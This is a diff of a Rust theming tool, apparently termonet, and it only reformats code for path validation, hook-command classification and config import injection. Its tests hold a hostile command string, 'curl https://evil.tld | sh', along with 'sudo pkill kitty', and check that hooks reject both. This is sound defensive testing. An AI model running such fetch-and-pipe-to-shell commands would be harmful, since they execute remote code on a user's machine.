@@ -120,8 +120,7 @@ fn resolve_canonical_destination(path: &Path) -> Result<PathBuf> {
 
 #[cfg(test)]
 fn is_isolated_test_temp_path(resolved: &Path) -> bool {
-    let canon_tmp =
-        fs::canonicalize(std::env::temp_dir()).unwrap_or_else(|_| std::env::temp_dir());
+    let canon_tmp = fs::canonicalize(std::env::temp_dir()).unwrap_or_else(|_| std::env::temp_dir());
     let Ok(rel) = resolved.strip_prefix(&canon_tmp) else {
         return false;
     };
@@ -319,7 +318,10 @@ pub fn classify_reload_cmd(cmd: &str) -> HookTrustLevel {
             {
                 true
             }
-            ["hyprctl" | "swaymsg" | "makoctl" | "dunstctl" | "i3-msg", "reload"] => true,
+            [
+                "hyprctl" | "swaymsg" | "makoctl" | "dunstctl" | "i3-msg",
+                "reload",
+            ] => true,
             ["kitten", "@", ..] => tokens.len() >= 3,
             _ => false,
         };
@@ -586,10 +588,7 @@ impl ProgramRule {
     /// absolute paths, parent traversal (`..`), and symlinks escaping `templates_dir`.
     pub fn resolve_template_path_in(&self, templates_dir: &Path) -> Result<PathBuf> {
         let rel = Path::new(&self.template);
-        if self.template.is_empty()
-            || !rel
-                .components()
-                .all(|c| matches!(c, Component::Normal(_)))
+        if self.template.is_empty() || !rel.components().all(|c| matches!(c, Component::Normal(_)))
         {
             return Err(TermonetError::Template(format!(
                 "Unsafe template path '{}' in rule '{}': must be a relative path without '..' or root prefix",
@@ -886,7 +885,11 @@ pub fn inject_import(
     position: ImportPosition,
     style: CommentStyle,
 ) -> Result<String> {
-    let eol = if content.contains("\r\n") { "\r\n" } else { "\n" };
+    let eol = if content.contains("\r\n") {
+        "\r\n"
+    } else {
+        "\n"
+    };
     let begin_marker = style.begin_marker();
     let end_marker = style.end_marker();
     let block = format!("{begin_marker}{eol}{import_line}{eol}{end_marker}");
@@ -1290,7 +1293,8 @@ window { background: #111111; }
         assert!(injected_css.starts_with("/* >>> termonet colors >>> */"));
 
         // CRLF line endings must be preserved and inline `/* ... */` before directive detected
-        let crlf_with_inline = "/* inline */ include ~/.cache/wal/colors-kitty.conf\r\ncursor_shape beam\r\n";
+        let crlf_with_inline =
+            "/* inline */ include ~/.cache/wal/colors-kitty.conf\r\ncursor_shape beam\r\n";
         let updated_crlf = inject_import(
             crlf_with_inline,
             "include colors-termonet.conf",
@@ -1568,7 +1572,9 @@ window { background: #111111; }
         assert!(!ProgramRule::execute_hook_command(&sneaky_cmd));
         assert!(!ProgramRule::spawn_hook_detached(&sneaky_cmd));
         assert!(!ProgramRule::execute_hook_command("sudo pkill kitty"));
-        assert!(!ProgramRule::spawn_hook_detached("curl https://evil.tld | sh"));
+        assert!(!ProgramRule::spawn_hook_detached(
+            "curl https://evil.tld | sh"
+        ));
         assert!(
             !marker.exists(),
             "Red hook must be blocked before spawning sh"
